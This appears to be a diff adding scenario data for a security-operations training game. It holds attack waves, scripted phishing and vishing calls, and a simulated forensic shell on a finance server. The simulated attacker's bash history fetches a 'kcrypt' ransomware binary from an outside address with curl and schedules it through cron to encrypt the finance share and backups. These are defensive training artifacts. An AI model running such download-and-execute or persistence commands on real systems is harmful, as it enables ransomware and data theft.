+   "label": "Accounts payable's morning payment run",
+   "owner": "Grace Liu, Accounts Payable",
+   "complaint": "Half of AP is locked out this morning. The payment run is short-handed.",
+   "brokenBy": [
+    "487efc4816d1f442d33ce468bc57165d0769446c707bef10512c2cdd4d237f81",
+    "0ab00b3b52c61e6304ac248c3ae73139b3d39c7007d6d762b3535f5ab790028b"
+   ]
+  },
+  {
+   "id": "s-rpt",
+   "label": "Dispatch morning reports",
+   "owner": "Miguel Reyes, Dispatch",
+   "complaint": "kl-rpt-01 went dark. No route reports this morning.",
+   "brokenBy": [
+    "3c17465bb989f70da33b5ce4020a3551250c35d8b764d6e877c335e62891a25c"
+   ]
+  }
+ ],
+ "waves": [
+  {
+   "id": "w-ssh",
+   "at": 40,
+   "title": "Back on the file server",
+   "from": "192.0.2.66",
+   "summary": "On the VPN session it opened at 11:52 PM, the attacker logs back in to kl-fs-01 as tbell to check on the payload.",
+   "route": [
+    "internet",
+    "fw",
+    "vpn",
+    "fs"
+   ],
+   "stopAt": "vpn",
+   "fwFlow": {
+    "src": "192.0.2.66",
+    "dst": "10.40.12.1",
+    "proto": "udp",
+    "port": 443
+   },
+   "spreadTo": [
+    "fs"
+   ],
+   "spreadText": "They're on kl-fs-01 again as tbell, copying the AP folder before they lock it.",
+   "blockedText": "The login failed. The account or its VPN session was already cut off.",
+   "explanation": "A stolen session is as good as a stolen password. Ending tbell's VPN session, disabling the account, or dropping 192.0.2.66 at the firewall would each have stopped this. Disabling the account alone stops new logins; ending sessions kicks out the one already in.",
+   "blockedBy": [
+    "2dda9dbafc96e7d409cdfec1258e0f39f1203046b46d771ae5dffa04da88d576",
+    "4bf38ec7db555c1d7b7f174b7c61a1a1804d720a7c679ec3bb44d3c623cc13e1",
+    "7e5df9ba217b74e28cebfc8f4c07c8755b73f5a0a9ae6e44cf6727e16a24399d"
+   ]
+  },
+  {
+   "id": "w-lure",
+   "at": 110,
+   "title": "The lure goes out again",
+   "from": "harborpoint-fuel.co",
+   "summary": "The attacker sends the Harbor Point remittance email to 46 more Kestrel staff, with the same link to the fake sign-in page.",
+   "route": [
+    "internet",
+    "mx",
+    "staff"
+   ],
+   "stopAt": "mx",
+   "spreadTo": [
+    "staff"
+   ],
+   "spreadText": "A dispatcher on the early shift typed their password into the fake page.",
+   "blockedText": "The gateway bounced all 46 messages, or the link inside them went nowhere.",
+   "explanation": "Once a phishing domain is known, block it before it's used twice. Blocking the sender (harborpoint-fuel.co) stops the mail; blocking the fake sign-in page (kestrel-sso.net) makes any copy that gets through harmless. Purging the first message helps the three people who already had it, but it doesn't stop a new send.",
+   "blockedBy": [
+    "939e64c1be94106d1d1d17bd73dcb870edf21dca356dac27f0b90cd16f160247",
+    "0d88f5c10b76a40e44e097649f759795ade0bd11126e173f5a8036234f5392ee"
+   ]
+  },
+  {
+   "id": "w-kcrypt",
+   "at": 240,
+   "title": "Ransomware at 4:00 AM",
+   "from": "cron on kl-fs-01",
+   "summary": "tbell's crontab runs /var/tmp/.kfc/kcrypt at 4:00, encrypting /srv/finance and then reaching for the backups.",
+   "route": [
+    "fs",
+    "bkp"
+   ],
+   "stopAt": "fs",
+   "spreadTo": [
+    "fs",
+    "bkp"
+   ],
+   "spreadText": "kcrypt ran. /srv/finance is encrypted, and it's working on the backup share.",
+   "blockedText": "Cron fired, found nothing at /var/tmp/.kfc/kcrypt, and gave up.",
+   "explanation": "The payload was already on the server, scheduled by cron as tbell. Disabling the account doesn't stop a cron job (Night 2's lesson), and isolating the server doesn't stop a program that encrypts its own disk. Only removing the payload stops it, and finding it took the shell: tbell's .bash_history and crontab both name the path.",
+   "blockedBy": [
+    "ad8cc1c8cb96ff59200c36a2044cb7e8147ff5e8e3164f8b815d0e005054ea8a",
+    "ebdd2fba42615af0a48ff66d1618b81042c180d1b91d3c6381545f4f2377b0af"
+   ]
+  },
+  {
+   "id": "w-forward",
+   "at": 310,
+   "title": "The payment approval walks out",
+   "from": "tbell's mailbox",
+   "summary": "Owen's 5:10 AM email approving Friday's vendor payments lands in tbell's inbox, and a hidden rule forwards it outside.",
+   "route": [
+    "mbx",
+    "mx",
+    "internet"
+   ],
+   "stopAt": "mbx",
+   "spreadTo": [
+    "mbx"
+   ],
+   "spreadText": "The approval, with every vendor's bank details, went to remit.desk@hp-remittance.net.",
+   "blockedText": "No rule fired. The approval stayed inside Kestrel.",
+   "explanation": "Attackers who get into a mailbox often leave a forwarding rule behind, so mail keeps flowing to them after the password is changed. A mailbox rule runs on the server, so disabling the account doesn't stop it. The mail audit log showed New-InboxRule for tbell at 11:54 PM.",
+   "blockedBy": [
+    "78988b25bd14431b3f027c285fa0399ddec4a03398a4bf3133fa3f2a0386a4e7"
+   ]
+  },
+  {
+   "id": "w-mfa",
+   "conditional": true,
+   "delay": 8,
+   "title": "VPN login with a fresh MFA phone",
+   "from": "192.0.2.66",
+   "summary": "With tbell switched back on and MFA moved to their phone, the attacker signs in to the VPN and approves their own push.",
+   "route": [
+    "internet",
+    "fw",
+    "vpn",
+    "idp"
+   ],
+   "stopAt": "vpn",
+   "fwFlow": {
+    "src": "192.0.2.66",
+    "dst": "10.40.12.1",
+    "proto": "udp",
+    "port": 443
+   },
+   "spreadTo": [
+    "vpn"
+   ],
+   "spreadText": "They're back on the VPN as tbell, and this time they approve their own MFA.",
+   "blockedText": "The login didn't get through.",
+   "explanation": "Giving a caller an account back, with MFA on their phone, hands over the account. Only the firewall block on their address, or disabling tbell again, stood in the way.",
+   "blockedBy": [
+    "2dda9dbafc96e7d409cdfec1258e0f39f1203046b46d771ae5dffa04da88d576"
+   ]
+  }
+ ],
+ "calls": {
+  "brief": {
+   "id": "n5-brief",
+   "caller": "Rhea Vance",
+   "role": "SOC Manager",
+   "number": "x4410",
+   "lcd": "R VANCE  SOC MGR",
+   "voice": {
+    "prefer": [
+     "Samantha",
+     "Microsoft Aria Online",
+     "Microsoft Jenny Online",
+     "Google US English",
+     "Microsoft Zira",
+     "Karen",
+     "Moira",
+     "Tessa",
+     "Victoria"
+    ],
+    "rate": 1,
+    "pitch": 1
+   },
+   "replayTitle": "Night 5: everything at once",
+   "lines": [
+    {
+     "text": "Hey. Last one. I know. I wasn't going to call, and then I couldn't sleep, so here I am."
+    },
+    {
+     "text": "Last night held. The map stayed mostly green. Whatever they were doing on kl-rpt-01, they're not doing it anymore.",
+     "say": "Last night held. The map stayed mostly green. Whatever they were doing on K L report oh one, they're not doing it anymore."
+    },
+    {
+     "text": "But Noor's new detection rule fired about ten minutes before your shift. A VPN login, on an accounts payable account, from an address we have never seen."
+    },
+    {
+     "text": "If that's them, they didn't come back through a server. They came back through a person. Which means it started in somebody's inbox, probably hours ago."
+    },
+    {
+     "text": "So tonight you get all of it. The mail queue. A read-only shell on the finance file server, kl-fs-01. The SIEM, with mail, web proxy, VPN and MFA logs. And the response console, with the real buttons.",
+     "say": "So tonight you get all of it. The mail queue. A read-only shell on the finance file server, K L F S oh one. The SIEM, with mail, web proxy, V P N and M F A logs. And the response console, with the real buttons."
+    },
+    {
+     "text": "Every button in that console does something right away. Disable an account, end a session, block a domain. Pick wrong, and real people can't work in the morning. So trace it first. Then act."
+    },
+    {
+     "text": "Here's the part I hate. Three wrong calls tonight, and we treat it as a breach. Report a real email as fake, trust a fake one, push the wrong button, or let them through. Three of those, and the day crew walks into a disaster."
+    },
+    {
+     "text": "No hints. You don't need them. You've done every one of these things already. Just not all at once."
+    },
+    {
+     "text": "And they'll try to talk to you. If anybody calls asking for access, you know what to do.",
+     "pause": 800
+    },
+    {
+     "text": "Okay. Six hours. Survive it. I'll be up."
+    }
+   ]
+  },
+  "vish": {
+   "id": "n5-vish",
+   "at": 160,
+   "caller": "Tariq Bell",
+   "role": "Caller ID: (555) 010-0143",
+   "number": "(555) 010-0143",
+   "lcd": "(555) 010-0143  MOBILE",
+   "voice": {
+    "prefer": [
+     "Daniel",
+     "Microsoft Guy Online",
+     "Google UK English Male",
+     "Microsoft David",
+     "Alex",
+     "Fred",
+     "Rishi",
+     "Aaron"
+    ],
+    "rate": 1.12,
+    "pitch": 0.9
+   },
+   "lines": [
+    {
+     "text": "Hi, is this the security desk? Oh, thank God. This is Tariq Bell, in accounts payable."
+    },
+    {
+     "text": "Sorry, I know it's late. I'm at the airport. I'm flying out to Harbor Point's office for the invoice thing, and my phone wiped itself in the update, and now my Kestrel account is locked."
+    },
+    {
+     "text": "I've got the payment run in the morning and Owen will kill me if it doesn't go. Owen Hale, my manager. He said to call you directly."
+    },
+    {
+     "text": "I just need you to turn my account back on and move my sign-in approvals to this phone. This number. It takes, like, a minute."
+    },
+    {
+     "text": "Boarding is in ten minutes. Can you do it while I'm on the line?"
+    }
+   ],
+   "choices": [
+    {
+     "id": "enable",
+     "label": "Turn his account back on and move his MFA to this phone"
+    },
+    {
+     "id": "callback",
+     "label": "Say you'll call him back on the number in the directory"
+    },
+    {
+     "id": "refuse",
+     "label": "Refuse and hang up"
+    }
+   ],
+   "outcomes": {
+    "enable": {
+     "lines": [
+      {
+       "text": "Okay. Okay, yeah, I got the text. Perfect.",
+       "pause": 900
+      },
+      {
+       "text": "You're a lifesaver. Seriously."
+      }
+     ],
+     "status": "Line disconnected",
+     "effect": {
+      "undo": [
+       "2dda9dbafc96e7d409cdfec1258e0f39f1203046b46d771ae5dffa04da88d576"
+      ],
+      "triggers": "w-mfa"
+     }
+    },
+    "refuse": {
+     "lines": [
+      {
+       "text": "Are you serious? I'm going to miss my flight.",
+       "pause": 500
+      },
+      {
+       "text": "Fine. Whatever."
+      }
+     ],
+     "status": "Line disconnected"
+    },
+    "callback": {
+     "lines": [
+      {
+       "text": "Call me back? I'm literally about to board, I don't...",
+       "pause": 600
+      },
+      {
+       "text": "...You know what, forget it."
+      }
+     ],
+     "status": "Line disconnected",
+     "then": "callback"
+    }
+   },
+   "explanation": "Vishing again, and this time it used a real name. The caller knew Tariq's name, his manager's name, and the Harbor Point invoice, all things the attacker read in Tariq's mailbox. The number wasn't the one in the directory, the story explained away every check (new phone, airport, boarding in ten minutes), and the ask was exactly what the attacker needed: the account back, with MFA on their own phone. Calling back on the directory number got the real Tariq, at home in bed.",
+   "rightHash": "5e956281e53a03f32f888032e89b4424091030e21703f007e2f6c7d87fdde464",
+   "okHashes": [
+    "3ba7d5e7ae5aea8bc4534d92b5eb31ffeb08f92bc912bffb85cf32d9c7d3531d",
+    "018842d03b4b4bec701800cb904c2189fff1159abd83a1a6691915fae2407570"
+   ]
+  },
+  "callback": {
+   "id": "n5-callback",
+   "caller": "Tariq Bell",
+   "role": "Directory: T. Bell, Accounts Payable",
+   "number": "(555) 010-0198",
+   "lcd": "CALLING T BELL  (555) 010-0198",
+   "outgoing": true,
+   "voice": {
+    "prefer": [
+     "Microsoft Ryan Online",
+     "Microsoft Andrew Online",
+     "Microsoft Mark",
+     "Tom",
+     "Alex",
+     "Aaron",
+     "Google US English",
+     "Fred"
+    ],
+    "rate": 0.9,
+    "pitch": 0.95
+   },
+   "lines": [
+    {
+     "text": "Mm. Hello? Who is this?"
+    },
+    {
+     "text": "The SOC? It's three in the morning. No. No, I'm home. I'm in bed. I didn't call anybody."
+    },
+    {
+     "text": "My phone's right here. It's fine.",
+     "pause": 600
+    },
+    {
+     "text": "Wait. Last night, before bed, it kept buzzing with those sign-in approvals. Like, ten of them. I thought it was broken, so I hit approve on one to make it stop."
+    },
+    {
+     "text": "That was bad. Wasn't it."
+    },
+    {
+     "text": "And that Harbor Point portal, this afternoon. It asked for my Kestrel password, and I... yeah. Okay. Do whatever you need to do with my account. I'm so sorry."
+    }
+   ]
+  },
+  "final": {
+   "id": "n5-final",
+   "caller": "Rhea Vance",
+   "role": "SOC Manager",
+   "number": "x4410",
+   "lcd": "R VANCE  SOC MGR",
+   "voice": {
+    "prefer": [
+     "Samantha",
+     "Microsoft Aria Online",
+     "Microsoft Jenny Online",
+     "Google US English",
+     "Microsoft Zira",
+     "Karen",
+     "Moira",
+     "Tessa",
+     "Victoria"
+    ],
+    "rate": 1,
+    "pitch": 1
+   },
+   "replayTitle": "Night 5: the last call",
+   "lines": [
+    {
+     "text": "It's six. I'm downstairs. I'm looking at the board right now."
+    },
+    {
+     "text": "Five nights. You read their phishing, you walked their shell, you found the data leaving in a place nobody looks, you locked the doors, and tonight you did all of it at once, against someone who knew our people by name."
+    },
+    {
+     "text": "The day crew is going to walk in and argue about the coffee machine. That's what a good night looks like from the outside. Nothing happened. You made nothing happen."
+    },
+    {
+     "text": "Go home. Sleep. Don't approve any push notifications you didn't ask for.",
+     "pause": 900
+    },
+    {
+     "text": "And, hey. Next time the schedule has an opening on nights, I'm putting your name on it. Thank you."
+    }
+   ]
+  },
+  "breach": {
+   "id": "n5-breach",
+   "caller": "Rhea Vance",
+   "role": "SOC Manager",
+   "number": "x4410",
+   "lcd": "R VANCE  SOC MGR",
+   "voice": {
+    "prefer": [
+     "Samantha",
+     "Microsoft Aria Online",
+     "Microsoft Jenny Online",
+     "Google US English",
+     "Microsoft Zira",
+     "Karen",
+     "Moira",
+     "Tessa",
+     "Victoria"
+    ],
+    "rate": 1,
+    "pitch": 1
+   },
+   "replayTitle": "Night 5: the breach call",
+   "lines": [
+    {
+     "text": "I saw. I'm in the car. I'm coming in."
+    },
+    {
+     "text": "Listen to me. Don't touch anything else. Write down every call you made and when you made it. That timeline is the most useful thing in the building right now."
+    },
+    {
+     "text": "We'll bring in the incident response firm, legal starts the notifications, and we'll restore what we can from backups.",
+     "pause": 700
+    },
+    {
+     "text": "This isn't on you alone. It started with an inbox at four in the afternoon. You were the last line, not the only one. Go through the report. Then we run it again."
+    }
+   ]
+  }
+ },
+ "terminal": {
+  "config": {
+   "maxInputLength": 200,
+   "scrollbackLines": 2000,
+   "noise": {}
+  },
+  "host": {
+   "hostname": "kl-fs-01",
+   "user": "soc-analyst",
+   "id": "uid=1004(soc-analyst) gid=1004(soc-analyst) groups=1004(soc-analyst),4(adm),1100(forensics)",
+   "timezone": "EST",
+   "firstPid": 30412,
+   "homes": {
+    "root": "/root",
+    "tbell": "/home/tbell",
+    "dprice": "/home/dprice",
+    "gliu": "/home/gliu",
+    "soc-analyst": "/home/soc-analyst",
+    "svc-backup": "/var/lib/kl-backup",
+    "finance-svc": "/srv/finance"
+   },
+   "loginBanner": [
+    "Kestrel Logistics · kl-fs-01 (finance file server)",
+    "Authorized use only. All activity is logged and reviewed by the Security Operations Center.",
+    "",
+    "Forensic session: read-only. Case KL-IR-2026-0050.",
+    "Last login: Mon Nov 30 09:04:51 2026 from 10.40.9.7"
+   ]
+  },
+  "fs": {
+   "/etc": {
+    "type": "dir"
+   },
+   "/etc/motd": {
+    "mtime": "Sep 21 09:30",
+    "lines": [
+     "Kestrel Logistics · kl-fs-01 (finance file server)",
+     "Shares: /srv/finance (AP, AR, payroll). Owner: Finance Systems.",
+     "Support: IT Service Desk, ext. 4400"
+    ]
+   },
+   "/etc/passwd": {
+    "mtime": "Nov 03 10:12",
+    "lines": [
+     "root:x:0:0:root:/root:/bin/bash",
+     "daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin",
+     "syslog:x:104:110::/home/syslog:/usr/sbin/nologin",
+     "sshd:x:110:65534::/run/sshd:/usr/sbin/nologin",
+     "svc-backup:x:998:998:Kestrel backup service:/var/lib/kl-backup:/usr/sbin/nologin",
+     "finance-svc:x:999:999:Finance share service:/srv/finance:/usr/sbin/nologin",
+     "gliu:x:1101:1100:Grace Liu,Accounts Payable:/home/gliu:/bin/bash",
+     "tbell:x:1102:1100:Tariq Bell,Accounts Payable:/home/tbell:/bin/bash",
+     "dprice:x:1103:1100:Devon Price,Accounts Payable:/home/dprice:/bin/bash",
+     "soc-analyst:x:1004:1004:SOC night shift (forensic, read-only):/home/soc-analyst:/bin/bash"
+    ]
+   },
+   "/etc/shadow": {
+    "denied": true,
+    "group": "shadow",
+    "mode": "-rw-r-----",
+    "mtime": "Nov 03 10:12",
+    "size": 1388
+   },
+   "/etc/crontab": {
+    "mtime": "Sep 21 09:30",
+    "lines": [
+     "# System-wide crontab for kl-fs-01.",
+     "SHELL=/bin/sh",
+     "PATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin",
+     "",
+     "# m  h  dom mon dow  user        command",
+     "17 *    * * *    root        cd / && run-parts --report /etc/cron.hourly",
+     "0  3    * * *    svc-backup  /usr/local/bin/kl-backup --share /srv/finance --to kl-bkp-01",
+     "25 6    * * *    root        cd / && run-parts --report /etc/cron.daily"
+    ]
+   },
+   "/etc/profile.d": {
+    "type": "dir"
+   },
+   "/etc/profile.d/kestrel-audit.sh": {
+    "mtime": "Sep 14 11:02",
+    "lines": [
+     "# Kestrel Logistics shell audit policy (SEC-STD-114)",
+     "# Append each command to ~/.bash_history as soon as it runs.",
+     "shopt -s histappend",
+     "export PROMPT_COMMAND='history -a'",
+     "readonly PROMPT_COMMAND"
+    ]
+   },
+   "/root": {
+    "type": "dir",
+    "denied": true,
+    "mode": "drwx------"
+   },
+   "/home": {
+    "type": "dir"
+   },
+   "/home/soc-analyst": {
+    "type": "dir",
+    "owner": "soc-analyst",
+    "mtime": "Dec 01 00:00"
+   },
+   "/home/soc-analyst/CASE-README.txt": {
+    "owner": "soc-analyst",
+    "mtime": "Nov 30 23:58",
+    "lines": [
+     "CASE KL-IR-2026-0050 · kl-fs-01",
+     "Opened by: R. Vance, SOC Manager",
+     "",
+     "Read-only forensic session on the finance file server. Nothing you type",
+     "can change this server. To act on what you find, use the response console.",
+     "",
+     "Noor's rule caught a VPN login on an accounts payable account at 11:52 PM.",
+     "The AP team keeps a shell here for their export scripts. If an AP account",
+     "was used tonight, find out what it did on this box.",
+     "",
+     "Logs are in /var/log. Per-user crontabs are in /var/spool/cron/crontabs.",
+     "Hidden names start with a dot.",
+     "",
+     "- RV"
+    ]
+   },
+   "/home/tbell": {
+    "type": "dir",
+    "owner": "tbell",
+    "mode": "drwxr-x---",
+    "mtime": "Nov 30 23:59"
+   },
+   "/home/tbell/.bash_history": {
+    "owner": "tbell",
+    "mode": "-rw-------",
+    "mtime": "Nov 30 23:59",
+    "lines": [
+     "ls /srv/finance/ap/2026",
+     "python3 ~/scripts/ap_export.py --week 48",
+     "ls -l ~/exports",
+     "exit",
+     "whoami",
+     "id",
+     "hostname",
+     "ls -la /srv/finance",
+     "du -sh /srv/finance/*",
+     "ls /srv/finance/ap/2026 | head",
+     "mkdir -p /var/tmp/.kfc",
+     "cd /var/tmp/.kfc",
+     "curl -s -o kcrypt http://192.0.2.66:8080/k5",
+     "chmod +x kcrypt",
+     "./kcrypt --check /srv/finance",
+     "echo 'Your files are locked. Instructions follow.' > READ_ME_KESTREL.txt",
+     "echo \"0 4 * * * /var/tmp/.kfc/kcrypt --path /srv/finance --then /mnt/backup --quiet\" | crontab -",
+     "crontab -l",
+     "cd ~",
+     "exit"
+    ]
+   },
+   "/home/tbell/.bashrc": {
+    "owner": "tbell",
+    "mtime": "Aug 04 08:00",
+    "lines": [
+     "# ~/.bashrc",
+     "alias ll='ls -l'",
+     "export PATH=$HOME/scripts:$PATH"
+    ]
+   },
+   "/home/tbell/scripts": {
+    "type": "dir",
+    "owner": "tbell",
+    "mtime": "Oct 12 14:20"
+   },
+   "/home/tbell/scripts/ap_export.py": {
+    "owner": "tbell",
+    "mode": "-rwxr-xr-x",
+    "mtime": "Oct 12 14:20",
+    "lines": [
+     "#!/usr/bin/env python3",
+     "\"\"\"Weekly AP export for the payment run. Reads /srv/finance/ap, writes ~/exports.\"\"\"",
+     "import csv, sys",
+     "# ... (export logic)"
+    ]
+   },
+   "/home/tbell/exports": {
+    "type": "dir",
+    "owner": "tbell",
+    "mtime": "Nov 30 15:20"
+   },
+   "/home/tbell/exports/ap_week48.csv": {
+    "owner": "tbell",
+    "mtime": "Nov 30 15:20",
+    "lines": [
+     "vendor,invoice,amount,due",
+     "Harbor Point Fuel Supply,2291,48612.50,2026-12-04",
+     "RoutePlanr Maps,8812,1240.00,2026-12-04",
+     "Cascade Tire & Fleet,10044,9318.77,2026-12-04"
+    ]
+   },
+   "/home/dprice": {
+    "type": "dir",
+    "owner": "dprice",
+    "mode": "drwxr-x---",
+    "mtime": "Nov 25 11:02"
+   },
+   "/home/dprice/.bash_history": {
+    "owner": "dprice",
+    "mode": "-rw-------",
+    "mtime": "Nov 25 11:02",
+    "lines": [
+     "ls /srv/finance/ar",
+     "cat /srv/finance/ar/aging_1124.csv | head",
+     "exit"
+    ]
+   },
+   "/home/gliu": {
+    "type": "dir",
+    "owner": "gliu",
+    "mode": "drwxr-x---",
+    "mtime": "Nov 30 16:10"
+   },
+   "/home/gliu/notes.txt": {
+    "owner": "gliu",
+    "mtime": "Nov 30 16:10",
+    "lines": [
+     "Fri 11/27: Harbor Point 'bank change' email for #2291. Called Linda on the vendor file number.",
+     "  She said they NEVER changed banks. Do not pay the new account. Reported to SOC.",
+     "Mon 11/30 3:45 PM: new Harbor Point email on the same thread, asks us to sign in to a portal.",
+     "  Did not click. Will forward to SOC tonight. Told Tariq and Devon not to click.",
+     "  Tariq says he already did. Devon says he opened it but closed the page."
+    ]
+   },
+   "/srv": {
+    "type": "dir"
+   },
+   "/srv/finance": {
+    "type": "dir",
+    "owner": "finance-svc",
+    "group": "finance",
+    "mtime": "Nov 30 17:02"
+   },
+   "/srv/finance/ap": {
+    "type": "dir",
+    "owner": "finance-svc",
+    "group": "finance"
+   },
+   "/srv/finance/ap/2026": {
+    "type": "dir",
+    "owner": "finance-svc",
+    "group": "finance",
+    "mtime": "Nov 30 15:20"
+   },
+   "/srv/finance/ap/2026/vendor_master.xlsx": {
+    "owner": "finance-svc",
+    "group": "finance",
+    "mtime": "Nov 27 09:20",
+    "binary": "Microsoft Excel 2007+",
+    "size": 188412
+   },
+   "/srv/finance/ap/2026/payment_run_week48.xlsx": {
+    "owner": "finance-svc",
+    "group": "finance",
+    "mtime": "Nov 30 15:20",
+    "binary": "Microsoft Excel 2007+",
+    "size": 96220
+   },
+   "/srv/finance/ar": {
+    "type": "dir",
+    "owner": "finance-svc",
+    "group": "finance"
+   },
+   "/srv/finance/ar/aging_1124.csv": {
+    "owner": "finance-svc",
+    "group": "finance",
+    "mtime": "Nov 24 17:00",
+    "lines": [
+     "customer,days,amount",
+     "Lakeview Grocers,30,12880.00",
+     "Pinecrest Hardware,60,4410.25"
+    ]
+   },
+   "/srv/finance/payroll": {
+    "type": "dir",
+    "owner": "finance-svc",
+    "group": "payroll",
+    "mode": "drwxr-x---",
+    "denied": true
+   },
+   "/var": {
+    "type": "dir"
+   },
+   "/var/tmp": {
+    "type": "dir",
+    "mode": "drwxrwxrwt",
+    "mtime": "Nov 30 23:57"
+   },
+   "/var/tmp/.kfc": {
+    "type": "dir",
+    "owner": "tbell",
+    "group": "finance",
+    "mtime": "Nov 30 23:58"
+   },
+   "/var/tmp/.kfc/kcrypt": {
+    "owner": "tbell",
+    "group": "finance",
+    "mode": "-rwxr-xr-x",
+    "mtime": "Nov 30 23:57",
+    "binary": "ELF 64-bit LSB executable, x86-64, statically linked, stripped",
+    "size": 2213888
+   },
+   "/var/tmp/.kfc/READ_ME_KESTREL.txt": {
+    "owner": "tbell",
+    "group": "finance",
+    "mtime": "Nov 30 23:58",
+    "lines": [
+     "Your files are locked. Instructions follow."
+    ]
+   },
+   "/var/tmp/kl-backup.lock": {
+    "owner": "svc-backup",
+    "mtime": "Nov 30 03:00",
+    "lines": [
+     "pid=2211"
+    ]
+   },
+   "/var/spool": {
+    "type": "dir"
+   },
+   "/var/spool/cron": {
+    "type": "dir"
+   },
+   "/var/spool/cron/crontabs": {
+    "type": "dir",
+    "mode": "drwx-wx--T",
+    "group": "crontab"
+   },
+   "/var/spool/cron/crontabs/tbell": {
+    "owner": "tbell",
+    "group": "crontab",
+    "mode": "-rw-------",
+    "mtime": "Nov 30 23:59",
+    "lines": [
+     "# DO NOT EDIT THIS FILE - edit the master and reinstall.",
+     "# (- installed on Mon Nov 30 23:59:02 2026)",
+     "0 4 * * * /var/tmp/.kfc/kcrypt --path /srv/finance --then /mnt/backup --quiet"
+    ]
+   },
+   "/var/log": {
+    "type": "dir",
+    "mode": "drwxrwxr-x",
+    "group": "syslog"
+   },
+   "/var/log/auth.log": {
+    "owner": "syslog",
+    "group": "adm",
+    "mode": "-rw-r-----",
+    "mtime": "Dec 01 00:00",
+    "live": true,
+    "sortByTime": true,
+    "lines": [
+     "Nov 30 09:04:51 kl-fs-01 sshd[20114]: Accepted publickey for soc-analyst from 10.40.9.7 port 50211 ssh2",
+     "Nov 30 15:12:40 kl-fs-01 sshd[22780]: Accepted password for tbell from 10.40.12.77 port 61002 ssh2",
+     "Nov 30 15:12:40 kl-fs-01 sshd[22780]: pam_unix(sshd:session): session opened for user tbell(uid=1102) by (uid=0)",
+     "Nov 30 15:21:03 kl-fs-01 sshd[22780]: pam_unix(sshd:session): session closed for user tbell",
+     "Nov 30 23:56:31 kl-fs-01 sshd[24410]: Accepted password for tbell from 10.40.12.140 port 51544 ssh2",
+     "Nov 30 23:56:31 kl-fs-01 sshd[24410]: pam_unix(sshd:session): session opened for user tbell(uid=1102) by (uid=0)",
+     "Nov 30 23:59:40 kl-fs-01 sshd[24410]: pam_unix(sshd:session): session closed for user tbell",
+     "Dec  1 00:00:12 kl-fs-01 sshd[24561]: Accepted publickey for soc-analyst from 10.40.9.7 port 50388 ssh2"
+    ],
+    "generate": [
+     {
+      "template": [
+       "{stamp} kl-fs-01 CRON[{pid}]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)",
+       "{stamp} kl-fs-01 CRON[{pid}]: pam_unix(cron:session): session closed for user root"
+      ],
+      "start": "2026-11-30T07:17:01",
+      "end": "2026-12-01T05:17:01",
+      "everySeconds": 3600,
+      "pidStart": 20010,
+      "seed": 51
+     }
+    ]
+   },
+   "/var/log/syslog": {
+    "owner": "syslog",
+    "group": "adm",
+    "mode": "-rw-r-----",
+    "mtime": "Dec 01 00:00",
+    "live": true,
+    "sortByTime": true,
+    "lines": [
+     "Nov 30 03:00:01 kl-fs-01 CRON[2210]: (svc-backup) CMD (/usr/local/bin/kl-backup --share /srv/finance --to kl-bkp-01)",
+     "Nov 30 03:41:18 kl-fs-01 kl-backup[2211]: finished: 14.2 GB to kl-bkp-01:/mnt/backup/finance",
+     "Nov 30 23:59:02 kl-fs-01 crontab[24488]: (tbell) REPLACE (tbell)",
+     "Dec  1 00:00:01 kl-fs-01 cron[611]: (tbell) RELOAD (crontabs/tbell)",
+     "Dec  1 03:00:01 kl-fs-01 CRON[25102]: (svc-backup) CMD (/usr/local/bin/kl-backup --share /srv/finance --to kl-bkp-01)",
+     "Dec  1 03:39:55 kl-fs-01 kl-backup[25103]: finished: 14.2 GB to kl-bkp-01:/mnt/backup/finance"
+    ],
+    "generate": [
+     {
+      "template": "{stamp} kl-fs-01 CRON[{pid}]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)",
+      "start": "2026-11-30T07:17:01",
+      "end": "2026-12-01T05:17:01",
+      "everySeconds": 3600,
+      "pidStart": 20010,
+      "seed": 52
+     },
+     {
+      "template": "{stamp} kl-fs-01 smbd[{pid}]: connect to service finance initially as user {user} from {ip}",
+      "start": "2026-11-30T08:02:00",
+      "end": "2026-11-30T17:40:00",
+      "everySeconds": [
+       300,
+       1500
+      ],
+      "pidStart": 15000,
+      "seed": 53,
+      "values": {
+       "user": [
+        "gliu",
+        "tbell",
+        "dprice",
+        "ohale"
+       ],
+       "ip": [
+        "10.40.12.71",
+        "10.40.12.77",
+        "10.40.12.83",
+        "10.40.12.90"
+       ]
+      }
+     }
+    ]
+   }
+  },
+  "last": {
+   "entries": [
+    {
+     "user": "soc-analyst",
+     "text": "soc-anal pts/0        10.40.9.7        Tue Dec  1 00:00   still logged in"
+    },
+    {
+     "user": "tbell",
+     "text": "tbell    pts/1        10.40.12.140     Mon Nov 30 23:56 - 23:59  (00:03)"
+    },
+    {
+     "user": "tbell",
+     "text": "tbell    pts/1        10.40.12.77      Mon Nov 30 15:12 - 15:21  (00:08)"
+    },
+    {
+     "user": "soc-analyst",
+     "text": "soc-anal pts/0        10.40.9.7        Mon Nov 30 09:04 - 09:31  (00:26)"
+    },
+    {
+     "user": "dprice",
+     "text": "dprice   pts/0        10.40.12.83      Wed Nov 25 10:58 - 11:02  (00:04)"
+    },
+    {
+     "user": "tbell",
+     "text": "tbell    pts/0        10.40.12.77      Mon Nov 23 15:10 - 15:19  (00:09)"
+    },
+    {
+     "user": "reboot",
+     "text": "reboot   system boot  5.15.0-126-gen   Sat Nov 21 05:40   still running"
+    }
+   ],
+   "footer": "wtmp begins Sat Nov 21 05:40:02 2026"
+  },
+  "ps": {
+   "shellPid": 30401,
+   "header": "USER         PID %CPU %MEM START   TIME COMMAND",
+   "rows": [
+    "root           1  0.0  0.1 Nov21   0:07 /sbin/init",
+    "root         611  0.0  0.0 Nov21   0:00 /usr/sbin/cron -f",
+    "root         640  0.0  0.1 Nov21   0:01 sshd: /usr/sbin/sshd -D [listener] 0 of 10-100 startups",
+    "syslog       655  0.0  0.0 Nov21   0:01 /usr/sbin/rsyslogd -n",
+    "root         702  0.1  0.9 Nov21   4:12 /usr/sbin/smbd --foreground --no-process-group",
+    "root         731  0.0  0.4 Nov21   0:40 /opt/kl-agent/bin/kl-agent --report kl-edr-01",
+    {
+     "text": "svc-backup 25103 22.0  1.1 03:00   2:12 /usr/local/bin/kl-backup --share /srv/finance --to kl-bkp-01",
+     "from": 180,
+     "to": 220
+    }
+   ]
+  },
+  "ss": {
+   "header": "Netid State  Recv-Q Send-Q      Local Address:Port      Peer Address:Port",
+   "rows": [
+    "tcp   LISTEN 0      128              0.0.0.0:22             0.0.0.0:*",
